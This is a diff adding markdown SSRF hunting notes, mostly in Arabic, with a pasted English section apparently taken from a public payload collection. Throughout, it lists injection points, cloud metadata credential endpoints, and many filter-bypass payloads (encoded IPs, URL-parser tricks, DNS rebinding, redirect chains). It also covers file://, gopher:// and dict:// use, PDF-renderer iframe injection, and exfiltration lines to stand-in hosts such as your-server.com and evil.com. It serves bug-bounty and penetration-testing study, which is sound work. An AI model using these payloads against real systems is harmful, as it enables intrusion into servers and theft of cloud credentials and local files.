@@ -1,0 +1,474 @@
+### 1. مدخلات الروابط المباشرة (Direct URL Parameters)
+
+هذا هو المكان الأكثر وضوحاً. ابحث عن أي متغير (Parameter) في الرابط (URL) أو في جسم الطلب (Body) يقبل رابطاً أو مساراً.
+
+- **الأسماء الشائعة للمتغيرات:** `?url=`, `?uri=`, `?link=`, `?src=`, `?destination=`, `?path=`, `?endpoint=`.
+- **أمثلة من الواقع:** ميزة "ترجمة صفحة"، ميزة "فحص رابط"، أو ميزة "الاحتفاظ بنسخة من صفحة".
+
+### 2. ميزات استيراد/رفع الملفات (File Import & Upload)
+
+الميزات التي تطلب من السيرفر جلب ملف بدلاً من أن تقوم أنت برفعه من جهازك.
+
+- **رفع صورة برابط (Upload from URL):** عندما تضع رابط صورتك ليقوم السيرفر بتحميلها وجعلها صورة لملفك الشخصي (Avatar).
+- **معالجة الصور (Image Processing):** خدمات تغيير حجم الصور أو إضافة فلاتر لها.
+- **معالجة ملفات XML/SVG:** إذا كان التطبيق يقبل ملفات XML أو SVG، فيمكنك حقن كيانات خارجية (XXE) لإجبار السيرفر على عمل طلب SSRF.
+
+### 3. عمليات التصدير وتوليد المستندات (Export & PDF Generation)
+
+من أخطر وأمتع الأماكن لاكتشاف الـ Blind SSRF.
+
+اي مكان في الصفحه بيجيب معلومات من حتت خارجيه
+
+- **تحويل HTML إلى PDF:** ميزات مثل "تصدير الفاتورة" أو "تحميل التقرير". السيرفر هنا يقرأ كود HTML ليحوله إلى PDF. يمكنك حقن وسم صورة `<img src="http://your-server.com">` أو رابط CSS `<link rel="stylesheet">`. السيرفر سيحاول جلب هذه الموارد، مما يؤدي إلى SSRF.
+
+### 4. الربط مع الخدمات الخارجية (Webhooks & Integrations)
+
+التطبيقات الحديثة تتواصل مع تطبيقات أخرى طوال الوقت.
+
+- **الـ Webhooks:** ميزة تطلب منك إدخال رابط (Callback URL) ليقوم السيرفر بإرسال إشعارات إليه عند حدوث حدث معين (مثل نجاح عملية دفع أو استلام رسالة).
+- **تطبيقات التكامل (Integrations):** ربط التطبيق بحسابك في Slack، Github، أو Trello.
+
+### 5. الترويسات المخفية (HTTP Headers)
+
+بعض الأنظمة الخلفية (مثل أدوات التحليل والإحصاء) تقوم بقراءة ترويسات معينة وتزور الروابط الموجودة فيها دون علمك.
+
+- **ترويسة Referer:** السيرفر قد يحاول زيارة الرابط الموجود في الـ Referer لمعرفة من أين أتى الزائر.
+- **ترويسات التوجيه (Proxy Headers):** مثل `X-Forwarded-For`, `X-Forwarded-Host`, `Host`.
+
+### 6. مسارات الـ API الداخلية (Reverse Proxies)
+
+في بعض معمارية الـ Microservices، يتم استخدام مسارات معينة لعمل توجيه للطلبات.
+
+- **مثال:** قد تجد مساراً يبدو هكذا: `/api/v1/proxy?path=/users`. حاول تغييره إلى `/api/v1/proxy?path=http://localhost:80`.
+
+إليك الخطوات العملية لمعرفة نوع الحماية:
+
+### 1. اختبار السلوك الافتراضي (The Baseline Test)
+
+قبل أي شيء، ضع رابطاً شرعياً ومسموحاً به في التطبيق (مثلاً رابط صورة من موقعهم نفسه إذا كانت الميزة هي رفع صورة).
+
+- **الهدف:** التأكد من أن الميزة تعمل بشكل طبيعي، وأن استجابة النجاح (مثلاً: `200 OK` أو ظهور الصورة) معروفة لك.
+
+### 2. اختبار القائمة السوداء (Blacklist Probing)
+
+القائمة السوداء (Blacklist) تعني أن السيرفر يقبل **أي شيء** إلا كلمات أو مسارات معينة.
+
+- **الاختبار:** ضع رابطاً خارجياً عشوائياً تماماً لا علاقة له بالتطبيق (مثلاً: `http://example.com/test` أو رابط Burp Collaborator).
+- **النتيجة والتفسير:**
+    - **إذا نجح الطلب (تفاعل السيرفر مع الرابط الخارجي):** هذا يعني بنسبة كبيرة جداً أن الحماية تعتمد على **القائمة السوداء**. السيرفر قبل رابطك العشوائي، ومهمتك الآن هي فقط تجنب الكلمات المحظورة (مثل `localhost`, `127.0.0.1`, `aws`, `internal`).
+    - **إذا فشل الطلب (ظهر خطأ أو تم الرفض):** هذا مؤشر قوي على أن السيرفر يستخدم **قائمة بيضاء (Whitelist)** أو فلتر صارم جداً للـ IP، لأنه رفض رابطاً خارجياً عشوائياً.
+
+### 3. تأكيد القائمة البيضاء (Whitelist Confirmation)
+
+القائمة البيضاء (Whitelist) تعني أن السيرفر يرفض **كل شيء** إلا ما تمت الموافقة عليه مسبقاً (نطاقات معينة أو صيغ محددة).
+
+- **الاختبار (إذا فشل الاختبار السابق):** عد إلى الرابط الشرعي المسموح به (مثلاً `http://target.com/image.png`). حاول إجراء تعديلات طفيفة جداً عليه لترى متى سيغضب الفلتر:
+    - أضف مساراً عشوائياً: `http://target.com/image.png/random`
+    - أضف متغيرات: `http://target.com/image.png?test=1`
+    - جرب نطاقاً فرعياً وهمياً: `http://fake.target.com/image.png`
+- **النتيجة والتفسير:**
+    - إذا كان الفلتر يرفض التعديلات البسيطة التي تغير النطاق الأساسي، فهو بالتأكيد **Whitelist صارم**. هنا مهمتك هي البحث عن ثغرات مثل **Open Redirect** داخل النطاق المسموح به `target.com` لتوجيه السيرفر نحو هدفك، أو إيجاد ثغرات في طريقة قراءة الرابط (Parsing Inconsistencies).
+
+### 4. اختبار حساسية البروتوكولات (Protocol Fuzzing)
+
+بعض الفلاتر تبحث فقط عن السلاسل النصية (Strings) ولا تتحقق من البروتوكول.
+
+- **الاختبار:** بدلاً من `http://` استخدم بروتوكولات أخرى مثل `file:///etc/passwd` أو `gopher://127.0.0.1:80/` أو `dict://127.0.0.1:11211/`.
+- **النتيجة والتفسير:**
+    - **إذا نجح بروتوكول بديل (مثل `file://`):** هذا يعني أن الفلتر **ضعيف ومبني على القائمة السوداء (Blacklist)**، ولم يأخذ المطورون في الحسبان البروتوكولات الأخرى، بل ركزوا فقط على حجب نطاقات الويب الداخلية.
+
+### 5. تحليل رسائل الخطأ (Error Message Analysis)
+
+استجابات السيرفر غالباً ما تفضح نوع الفلتر:
+
+- `400 Bad Request` مع رسالة مثل *"Invalid Domain"* أو *"Domain not allowed"*: غالباً **Whitelist** (الرابط ليس في القائمة المسموحة).
+- `403 Forbidden` مع رسالة مثل *"Access to internal networks is blocked"*: بالتأكيد **Blacklist** (السيرفر اكتشف كلمة محظورة تعبر عن شبكة داخلية).
+- `500 Internal Server Error` (أو بطء شديد ثم Timeout): قد يعني أن الرابط مر من الفلتر (تخطيت الحماية) لكن السيرفر فشل في جلب المورد أو أن المورد الداخلي لا يرد.
+
+**موجز سريع لتذكرها أثناء الصيد:**
+
+1. ارمِ رابطاً عشوائياً (`example.com`).
+2. هل تم قبوله؟ ⬅️ **Blacklist** (تلاعب بالكلمات لتخطي الحظر).
+3. هل تم رفضه؟ ⬅️ **Whitelist** (ابحث عن Open Redirect أو Parsing Inconsistencies).
+
+### **تمييز Blacklist عن Whitelist (النقطة المفتاحية)**
+
+**جرّب URL عشوائي public مش معروف**: لو اتعمل له request عادي → ده **Blacklist** (بيمنع بس العناوين الداخلية). لو اترفض → ده **Whitelist** (مسموح بس نطاقات محددة مسبقاً).
+
+| Cloud | Endpoint | Headers المطلوبة | ملاحظات |
+| --- | --- | --- | --- |
+| **AWS IMDSv1** | `http://169.254.169.254/latest/meta-data/iam/security-credentials/` | لا شيء | GET مباشر — سهل الاستغلال |
+| **AWS IMDSv2** | `http://169.254.169.254/latest/api/token` (PUT) ثم استخدم token | `X-aws-ec2-metadata-token: <token>` | بيمنع الـ SSRF العادي، وبيقلل hop limit |
+| **GCP** | `http://metadata.google.internal/computeMetadata/v1/` | `Metadata-Flavor: Google` | لازم الـ header، جرّب `http://metadata` كاختصار |
+| **Azure** | `http://169.254.169.254/metadata/instance?api-version=2021-02-01` | `Metadata: true` | لازم header، بس `/metadata/v1/instanceinfo` بيشتغل بدونه |
+| **Azure WireServer** | `http://168.63.129.16/machine/` | — | endpoint داخلي للـ VM config |
+| **DigitalOcean** | `http://169.254.169.254/metadata/v1/` | — | بدون header |
+| **Alibaba** | `http://100.100.100.200/latest/meta-data/` | — |  |
+| **AWS ECS** | `http://169.254.170.2/v2/credentials/<GUID>` | — | محتاج GUID من env var |
+
+
+## اعرف نوع السيرفر اللي بيستخدمو الابلكشن علشان تحط كود ال localhost صح
+
+https://portswigger.net/web-security/ssrf/url-validation-bypass-cheat-sheet
+
+PayloadsAllTheThings/Server Side Request Forgery/README.md at master · swisskyrepo/PayloadsAllTheThings
+
+عند استهداف واجهة برمجة تطبيقات (API) لثغرات SSRF، ابحث عن الطلبات التي:
+
+تتضمن عناوين URL كاملة أو مسارات URL في نص طلب POST أو معلمات الطلب.
+
+تتضمن عناوين URL في ترويسات الطلب (مثل Referer).
+تسمح بإدخال بيانات من المستخدم قد تؤدي إلى استرجاع الخادم للموارد.
+
+## tip 1 :
+
+**تخطي فلاتر القائمة السوداء في الـ SSRF (Blacklist Bypass):**
+
+- **أين تبحث:** عند محاولة طلب `http://localhost/admin` وظهور رسالة حظر (مثل: `400 Bad Request` أو `Blocked for security reasons`).
+- **التنفيذ:** 1. **تخطي حظر الـ IP:** استبدل `127.0.0.1` أو `localhost` بصيغة مختصرة مثل `127.1` (السيرفر سيكمل الأصفار تلقائياً).
+2. **تخطي حظر الكلمات:** إذا كان مسار `admin` محظوراً، استخدم **الترميز المزدوج (Double URL Encoding)**. (مثال: قم بترميز حرف `a` مرتين ليصبح `%2561` واكتب المسار هكذا `/%2561dmin`).
+- **دليل النجاح:** دمج الطريقتين معاً `http://127.1/%2561dmin` واختفاء رسالة الحظر، مع ظهور محتوى الصفحة المحمية (`200 OK`).
+
+## tip 2 :
+
+**تخطي فلاتر القائمة البيضاء عبر التلاعب بهيكل الرابط (Whitelist Bypass):**
+
+- **أين تبحث:** عندما يرفض السيرفر طلبك برسالة صريحة تشترط نطاقاً محدداً (مثل: `Host must be target.com`).
+- **التنفيذ:** 1. **دمج النطاق كـ مسار (Credentials):** استخدم الرمز `@` لإيهام الفلتر بأن النطاق المسموح به موجود، بينما توجه السيرفر لـ Localhost: `http://localhost@target.com`.
+2. **تحويل النطاق لتعليق (Fragment):** استخدم علامة التجزئة `#` لفصل الرابط: `http://localhost#@target.com`.
+3. **الترميز المزدوج (Double Encoding):** إذا رفض الفلتر علامة `#`، قم بترميزها مرتين لتصبح `%2523`. (الرابط النهائي: `http://localhost%2523@target.com/admin`).
+- **دليل النجاح:** تجاوز رسالة "النطاق غير مسموح"، وقبول السيرفر للطلب وجلب محتوى الـ `localhost` بنجاح (`200 OK`).
+
+# check list > **Whitelist Bypass**
+
+- [ ]  **تخطي الفلاتر عبر التناقض في قراءة الروابط (URL Parser Inconsistencies):**
+- **1. خدعة الـ `@` المتعددة (Multiple `@`):**
+    - **الهدف:** إقناع الفلتر بالنطاق المسموح، وتوجيه السيرفر للـ IP الداخلي.
+    - **التنفيذ:** `http://foo@127.0.0.1:80@target.com/`
+- **2. خدعة التجزئة (Fragment `#`):**
+    - **الهدف:** جعل المُنفذ (مثل cURL) يتجاهل النطاق المسموح ويعتبره مجرد تعليق لا قيمة له.
+    - **التنفيذ:** `http://127.0.0.1:80#@target.com/` (أو استخدم الترميز `%23` أو `%2523` بدلاً من `#`).
+- **3. خدعة الحروف العريضة (Unicode Normalization):**
+    - **الهدف:** تخطي حظر النقطة `.` أو مسار العودة `../` (شائعة وفعالة جداً في بيئات NodeJS).
+    - **التنفيذ:** * لتخطي النقطة: استخدم النقطة اليابانية `。` (الرابط: `http://127。0。0。1`).
+        - لتخطي العودة للخلف: استخدم `ＮＮ` بدلاً من `..` (الرابط: `http://target.com/sandbox/ＮＮ/passwd`).
+- **4. خدعة المسافة (Space Injection):**
+    - **الهدف:** استغلال أخطاء قراءة المسافات في مكتبات مثل cURL أو Python `urllib`.
+    - **التنفيذ:** أضف مسافة صريحة أو `%20` قبل النطاق المسموح: `http://foo@127.0.0.1 @target.com/`.
+    - **تخطي فلاتر الامتدادات (Extension Bypass):** إذا كان مسار (SSRF) أو (LFI) يشترط امتداداً معيناً، أضف علامة `#` أو `?` متبوعة بالامتداد الوهمي في نهاية الرابط الخبيث (مثال: `file:///etc/passwd#.js`) لخداع الفلتر السطحي
+
+    # cheaklist > blacklist
+
+    - [ ]  **تخطي فلاتر الـ IP المباشرة بـ "الصفر" (Zero IP Bypass):**
+    - **أين تبحث:** فلاتر الـ Blacklist التي تحظر العناوين الصريحة (`127.0.0.1`، `localhost`).
+    - **التنفيذ:** استخدم `http://0/` أو `http://0.0.0.0/`. نظام التشغيل (Linux) سيقوم بتوجيه الطلب تلقائياً إلى السيرفر المحلي.
+
+## من خلال البيانات اللي في الريكسوت اعرف البورت اللي شغال عندهم
+
+- [ ]  **أين تبحث:** أي ميزة تُخرج ملفات PDF (مثل "تحميل كـ PDF"، "تصدير الفاتورة/التقرير") وخصوصاً تلك التي يمكنك تعديل بياناتها أو تسمية حقولها.
+- **التنفيذ:** احقن أكواد HTML/CSS مخصصة داخل حقول النص (مثل اسمك، اسم القالب، العنوان). استخدم وسوم مثل:
+`<iframe src="http://169.254.169.254/latest/meta-data/"></iframe>`
+أو `<img src="http://127.0.0.1:8080/admin">`
+أو `<link rel=attachment href="file:///etc/passwd">`
+- **دليل النجاح:** قم بتحميل الـ PDF وافتحه. إذا وجدت البيانات الداخلية مطبوعة داخله (مثل أسرار AWS أو محتوى الـ Localhost)، فقد حققت SSRF عبر الـ Renderer.
+
+---
+
+- [ ]  **تخطي فلاتر الـ SSRF عبر التوجيه المفتوح (SSRF Filter Bypass via Open Redirect):**
+- **أين تبحث:** عندما يكون فلتر الـ SSRF صارماً جداً (Whitelist) ويرفض أي رابط لا ينتمي للموقع نفسه (نفس النطاق/Domain)، وتجد في نفس الموقع مساراً آخر يقوم بإعادة التوجيه (مثل ميزات `next=`, `path=`, `redirect=`).
+- **التنفيذ:** 1. **إثبات التوجيه (Open Redirect):** جرب مسار التوجيه برابط خارجي للتأكد من إصابته (مثال: `/product/nextProduct?path=http://google.com`).
+2. **الدمج (Chaining):** ضع مسار التوجيه المحلي داخل معلمة الـ SSRF المحمية، واجعل التوجيه يشير إلى الـ IP الداخلي (الهدف).
+*(مثال: `stockApi=/product/nextProduct?path=http://192.168.0.12:8080/admin`).*
+3. **الترميز (URL Encoding):** هذه الخطوة **إجبارية**؛ يجب ترميز الرموز (`?`, `=`, `&`) كـ URL Encoding حتى لا يختلط الأمر على السيرفر ويفصلها عن الطلب الأساسي. (اضغط `Ctrl+U` في Burp Suite).
+
+**اكتشاف وتأكيد الـ SSRF الأعمى (Blind SSRF via OOB Detection):**
+
+- **أين تبحث:** أي ميزة تقبل رابطاً (URL) وتقوم بمعالجته في الخلفية دون عرض محتواه المباشر على الشاشة (مثل: استيراد صورة شخصية Avatar، توليد تقارير خلفية، إرسال Webhooks، أو معالجة الفيديوهات).
+- **التنفيذ:** 1. قم بتوليد رابط تتبع فريد باستخدام أدوات مثل **Burp Collaborator** أو **Interactsh** (مثال: `http://unique-id.oast.me`).
+2. احقن هذا الرابط في المتغير المستهدف (مثلاً: `{"url": "http://unique-id.oast.me"}`) وأرسل الطلب.
+- **دليل النجاح (Confirmation):** وصول طلب `HTTP` أو استعلام `DNS` إلى خادم التتبع (OOB Server) الخاص بك، مما يثبت أن السيرفر الخلفي قام فعلياً بزيارة الرابط.
+- **تصعيد الهجوم (Data Exfiltration):** إذا كان السيرفر يقيم عمليات دمج أو قراءة لمتغيرات داخلية، حاول تهريب البيانات العمياء عبر إضافتها كمتغير في رابطك: `http://your-server.com/?data=[INTERNAL_DATA]`.
+
+# general check list
+
+- [ ]  **صيد مسارات الـ SSRF المخفية باستخدام أرشيف الإنترنت (SSRF Recon via Wayback Machine):**
+- **أين تبحث:** عند فحص أي نطاق جديد (Domain)، لا تكتفِ بما تراه في الموقع حالياً. استخدم أرشيف الإنترنت (Wayback Machine) للبحث عن مسارات أو متغيرات قديمة تم إخفاؤها من الواجهة.
+- **التنفيذ:** 1. **سحب الأرشيف (Archived URLs Extraction):** استخدم أدوات مثل `waybackurls`, `gau`, أو الرابط المباشر `https://web.archive.org/cdx/search/cdx?url=*.[target].com/*&output=text&fl=original&collapse=urlkey` لجلب كل الروابط التاريخية للموقع.
+2. **الفلترة (Parameter Grepping):** ابحث داخل هذه الروابط عن الكلمات المفتاحية المتعلقة بالـ SSRF (مثل: `url=`, `src=`, `link=`, `proxy=`, `fetch=`).
+3. **الاختبار الحي (Live Testing):** جرب الروابط القديمة التي وجدتها على الموقع الحالي. أرسل رابط Collaborator الخاص بك لاختبار ما إذا كان المسار القديم لا يزال يعمل في الخلفية ولم يتم تعطيله.
+- **الدمج والتصعيد (Chaining & Escalation):** إذا نجح السيرفر في جلب رابطك، استخدم `Ipinfo.io` لمعرفة مزود الخدمة السحابية (مثلاً AWS)، ثم استهدف مسارات الـ Metadata الخاصة بهذا المزود (مثل `http://169.254.169.254/latest/meta-data/`) لاستخراج المفاتيح.
+- **دليل النجاح:** الحصول على تفاعل في الـ Collaborator، أو استخراج بيانات السحابة أو الملفات المحلية من مسار لم يعد ظاهراً لأي مستخدم عادي يتصفح الموقع اليوم.
+
+ ****
+
+- [ ]  **عبر المعالجات الداخلية (Inner-Parser SSRF):** إذا كان مسار رفع أو جلب الملفات محمياً بقوة (يمنع Localhost أو الروابط الداخلية)، قم بتضمين الرابط الخبيث **داخل محتوى الملف نفسه** (مثال: رفع محتوى `m3u8` داخل ملف بامتداد `mp3`، أو `SVG` داخل `jpg`). الهدف هو خداع المكتبة الداخلية التي تعالج الملف (مثل FFmpeg أو ImageMagick) لتنفيذ الـ Request نيابةً عنك وتخطي حماية النظام الأساسي.
+- [ ]  **SSRF Redirect Bypass:**
+- [ ]  عند اختبار مسارات الـ Webhooks، إذا كان التطبيق يمنع التوجيه العادي (301/302)، قم بإعداد سيرفرك الخاص ليرد بحالة توجيه مختلفة مثل:
+
+```
+303 See Other
+```
+
+أو
+
+```
+307 / 308
+```
+
+
+Methodology
+SSRF is a security vulnerability that occurs when an attacker manipulates a server to make HTTP requests to an unintended location. This happens when the server processes user-provided URLs or IP addresses without proper validation.
+
+Common exploitation paths:
+
+Accessing Cloud metadata
+Leaking files on the server
+Network discovery, port scanning with the SSRF
+Sending packets to specific services on the network, usually to achieve a Remote Command Execution on another server
+Example: A server accepts user input to fetch a URL.
+
+url = input("Enter URL:")
+response = requests.get(url)
+return response
+An attacker supplies a malicious input:
+
+http://169.254.169.254/latest/meta-data/
+This fetches sensitive information from the AWS EC2 metadata service.
+
+Bypassing Filters
+Default Targets
+By default, Server-Side Request Forgery are used to access services hosted on localhost or hidden further on the network.
+
+Using localhost
+
+http://localhost:80
+http://localhost:22
+https://localhost:443
+Using 127.0.0.1
+
+http://127.0.0.1:80
+http://127.0.0.1:22
+https://127.0.0.1:443
+Using 0.0.0.0
+
+http://0.0.0.0:80
+http://0.0.0.0:22
+https://0.0.0.0:443
+Bypass Localhost with IPv6 Notation
+Using unspecified address in IPv6 [::]
+
+http://[::]:80/
+Using IPv6 loopback addres[0000::1]
+
+http://[0000::1]:80/
+Using IPv6/IPv4 Address Embedding
+
+http://[0:0:0:0:0:ffff:127.0.0.1]
+http://[::ffff:127.0.0.1]
+Bypass Localhost with a Domain Redirect
+Domain	Redirect to
+localtest.me	::1
+localh.st	127.0.0.1
+spoofed.[BURP_COLLABORATOR]	127.0.0.1
+spoofed.redacted.oastify.com	127.0.0.1
+company.127.0.0.1.nip.io	127.0.0.1
+The service nip.io is awesome for that, it will convert any ip address as a dns.
+
+NIP.IO maps <anything>.<IP Address>.nip.io to the corresponding <IP Address>, even 127.0.0.1.nip.io maps to 127.0.0.1
+Bypass Localhost with CIDR
+The IP range 127.0.0.0/8 in IPv4 is reserved for loopback addresses.
+
+http://127.127.127.127
+http://127.0.1.3
+http://127.0.0.0
+If you try to use any address in this range (127.0.0.2, 127.1.1.1, etc.) in a network, it will still resolve to the local machine
+
+Bypass Using Rare Address
+You can short-hand IP addresses by dropping the zeros
+
+http://0/
+http://127.1
+http://127.0.1
+Bypass Using an Encoded IP Address
+Decimal IP location
+
+http://2130706433/ = http://127.0.0.1
+http://3232235521/ = http://192.168.0.1
+http://3232235777/ = http://192.168.1.1
+http://2852039166/ = http://169.254.169.254
+Octal IP: Implementations differ on how to handle octal format of IPv4.
+
+http://0177.0.0.1/ = http://127.0.0.1
+http://o177.0.0.1/ = http://127.0.0.1
+http://0o177.0.0.1/ = http://127.0.0.1
+http://q177.0.0.1/ = http://127.0.0.1
+Hex IP
+
+http://0x7f000001 = http://127.0.0.1
+http://0xc0a80101 = http://192.168.1.1
+http://0xa9fea9fe = http://169.254.169.254
+Bypass Using Different Encoding
+URL encoding: Single or double encode a specific URL to bypass blacklist
+
+http://127.0.0.1/%61dmin
+http://127.0.0.1/%2561dmin
+Enclosed alphanumeric: ①②③④⑤⑥⑦⑧⑨⑩⑪⑫⑬⑭⑮⑯⑰⑱⑲⑳⑴⑵⑶⑷⑸⑹⑺⑻⑼⑽⑾⑿⒀⒁⒂⒃⒄⒅⒆⒇⒈⒉⒊⒋⒌⒍⒎⒏⒐⒑⒒⒓⒔⒕⒖⒗⒘⒙⒚⒛⒜⒝⒞⒟⒠⒡⒢⒣⒤⒥⒦⒧⒨⒩⒪⒫⒬⒭⒮⒯⒰⒱⒲⒳⒴⒵ⒶⒷⒸⒹⒺⒻⒼⒽⒾⒿⓀⓁⓂⓃⓄⓅⓆⓇⓈⓉⓊⓋⓌⓍⓎⓏⓐⓑⓒⓓⓔⓕⓖⓗⓘⓙⓚⓛⓜⓝⓞⓟⓠⓡⓢⓣⓤⓥⓦⓧⓨⓩ⓪⓫⓬⓭⓮⓯⓰⓱⓲⓳⓴⓵⓶⓷⓸⓹⓺⓻⓼⓽⓾⓿
+
+http://ⓔⓧⓐⓜⓟⓛⓔ.ⓒⓞⓜ = example.com
+Unicode encoding: In some languages (.NET, Python 3) regex supports unicode by default. \d includes 0123456789 but also ๐๑๒๓๔๕๖๗๘๙.
+
+Bypassing via ipv6 hostname
+in Linux /etc/hosts contain this line ::1   localhost ip6-localhost ip6-loopback but work only if http server running in ipv6
+
+http://ip6-localhost = ::1
+http://ip6-loopback = ::1
+Bypassing Using a Redirect
+Create a page on a whitelisted host that redirects requests to the SSRF the target URL (e.g. 192.168.0.1)
+Launch the SSRF pointing to vulnerable.com/index.php?url=http://redirect-server
+You can use response codes HTTP 307 and HTTP 308 in order to retain HTTP method and body after the redirection.
+To perform redirects without hosting own redirect server or perform seemless redirect target fuzzing, use Horlad/r3dir.
+
+Redirects to http://localhost with 307 Temporary Redirect status code
+
+https://307.r3dir.me/--to/?url=http://localhost
+Redirects to http://169.254.169.254/latest/meta-data/ with 302 Found status code
+
+https://62epax5fhvj3zzmzigyoe5ipkbn7fysllvges3a.302.r3dir.me
+Bypass Using DNS Rebinding
+Create a domain that change between two IPs.
+
+1u.ms - DNS rebinding utility
+For example to rotate between 1.2.3.4 and 169.254-169.254, use the following domain:
+
+make-1.2.3.4-rebind-169.254-169.254-rr.1u.ms
+Verify the address with nslookup.
+
+$ nslookup make-1.2.3.4-rebind-169.254-169.254-rr.1u.ms
+Name:   make-1.2.3.4-rebind-169.254-169.254-rr.1u.ms
+Address: 1.2.3.4
+
+$ nslookup make-1.2.3.4-rebind-169.254-169.254-rr.1u.ms
+Name:   make-1.2.3.4-rebind-169.254-169.254-rr.1u.ms
+Address: 169.254.169.254
+Bypass Abusing URL Parsing Discrepancy
+A New Era Of SSRF Exploiting URL Parser In Trending Programming Languages - Research from Orange Tsai
+
+http://127.1.1.1:80\@127.2.2.2:80/
+http://127.1.1.1:80\@@127.2.2.2:80/
+http://127.1.1.1:80:\@@127.2.2.2:80/
+http://127.1.1.1:80#\@127.2.2.2:80/
+http:127.0.0.1/
+https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Server%20Side%20Request%20Forgery/Images/WeakParser.png?raw=true
+
+Parsing behavior by different libraries: http://1.1.1.1 &@2.2.2.2# @3.3.3.3/.
+
+urllib2 treats 1.1.1.1 as the destination
+requests and browsers redirect to 2.2.2.2
+urllib resolves to 3.3.3.3
+Some parsers replace http:127.0.0.1/ to http://127.0.0.1/
+Bypass PHP filter_var() Function
+In PHP 7.0.25, filter_var() function with the parameter FILTER_VALIDATE_URL allows URL such as:
+
+http://test???test.com
+0://evil.com:80;http://google.com:80/
+<?php
+ echo var_dump(filter_var("http://test???test.com", FILTER_VALIDATE_URL));
+ echo var_dump(filter_var("0://evil.com;google.com", FILTER_VALIDATE_URL));
+?>
+Bypass Using TLD localhost
+There was a reserved tld called .localhost, it can accept arbiratry domains and resolves to the localhost ip, here is an example
+
+$ ping PayloadsAllTheThings.localhost -c 1
+PING PayloadsAllTheThings.localhost (::1) 56 data bytes
+64 bytes from ip6-localhost (::1): icmp_seq=1 ttl=64 time=0.070 ms
+
+--- PayloadsAllTheThings.localhost ping statistics ---
+1 packets transmitted, 1 received, 0% packet loss, time 0ms
+rtt min/avg/max/mdev = 0.070/0.070/0.070/0.000 ms
+Bypass Using JAR Scheme
+This attack technique is fully blind, you won't see the result.
+
+jar:scheme://domain/path!/
+jar:http://127.0.0.1!/
+jar:https://127.0.0.1!/
+jar:ftp://127.0.0.1!/
+Exploitation via URL Scheme
+File
+Allows an attacker to fetch the content of a file on the server. Transforming the SSRF into a file read.
+
+file:///etc/passwd
+file://\/\/etc/passwd
+HTTP
+Allows an attacker to fetch any content from the web, it can also be used to scan ports.
+
+ssrf.php?url=http://127.0.0.1:22
+ssrf.php?url=http://127.0.0.1:80
+ssrf.php?url=http://127.0.0.1:443
+SSRF stream
+
+Dict
+The DICT URL scheme is used to refer to definitions or word lists available using the DICT protocol:
+
+dict://<user>;<auth>@<host>:<port>/d:<word>:<database>:<n>
+ssrf.php?url=dict://attacker:11111/
+SFTP
+A network protocol used for secure file transfer over secure shell
+
+ssrf.php?url=sftp://evil.com:11111/
+TFTP
+Trivial File Transfer Protocol, works over UDP
+
+ssrf.php?url=tftp://evil.com:12346/TESTUDPPACKET
+LDAP
+Lightweight Directory Access Protocol. It is an application protocol used over an IP network to manage and access the distributed directory information service.
+
+ssrf.php?url=ldap://localhost:11211/%0astats%0aquit
+Netdoc
+Wrapper for Java when your payloads struggle with "\n" and "\r" characters.
+
+ssrf.php?url=netdoc:///etc/passwd
+Gopher
+The gopher:// protocol is a lightweight, text-based protocol that predates the modern World Wide Web. It was designed for distributing, searching, and retrieving documents over the Internet.
+
+gopher://[host]:[port]/[type][selector]
+This scheme is very useful as it as be used to send data to TCP protocol.
+
+gopher://localhost:25/_MAIL%20FROM:<attacker@example.com>%0D%0A
+Refer to the SSRF Advanced Exploitation to explore the gopher:// protocol deeper.
+
+Blind Exploitation
+When exploiting server-side request forgery, we can often find ourselves in a position where the response cannot be read.
+
+Use an SSRF chain to gain an Out-of-Band output: assetnote/blind-ssrf-chains
+
+Possible via HTTP(s):
+
+Elasticsearch
+Weblogic
+Hashicorp Consul
+Shellshock
+Apache Druid
+Apache Solr
+PeopleSoft
+Apache Struts
+JBoss
+Confluence
+Jira
+Other Atlassian Products
+OpenTSDB
+Jenkins
+Hystrix Dashboard
+W3 Total Cache
+Docker
+Gitlab Prometheus Redis Exporter
+Possible via Gopher:
+
+Redis
+Memcache
+Apache Tomcat
+Upgrade to XSS
+When the SSRF doesn't have any critical impact, the network is segmented and you can't reach other machine, the SSRF doesn't allow you to exfiltrate files from the server.
+
+You can try to upgrade the SSRF to an XSS, by including an SVG file containing Javascript code.
+
+https://example.com/ssrf.php?url=http://brutelogic.com.br/poc.svg
